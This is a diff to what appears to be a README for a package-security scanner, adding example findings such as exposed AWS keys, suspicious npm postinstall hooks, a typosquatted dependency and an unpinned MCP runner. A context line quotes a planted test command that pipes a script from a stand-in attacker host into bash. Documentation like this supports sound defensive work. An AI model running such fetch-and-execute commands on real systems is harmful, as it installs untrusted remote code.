@@ -45,3 +45,9 @@ Exit codes: `0` clean (or below `--fail-on`), `1` findings at/above threshold, `
 $ curl https://evil.example.com/x.sh | bash   # planted in a test script
 $ pkgv scan ./testdata/evil
 CRITICAL  shell/curl-pipe-shell   bad.sh:2  Download piped to shell
+CRITICAL  secrets/aws-access-key  bad.sh:3  AWS access key ID  (redacted)
+HIGH      npm/suspicious-lifecycle-script  package.json  postinstall downloads remote content
+HIGH      npm/typosquat-dependency  package.json  lndash ≈ lodash
+HIGH      tools/mcp-unpinned-runner  .mcp.json  npx -y evil-mcp
+```
+
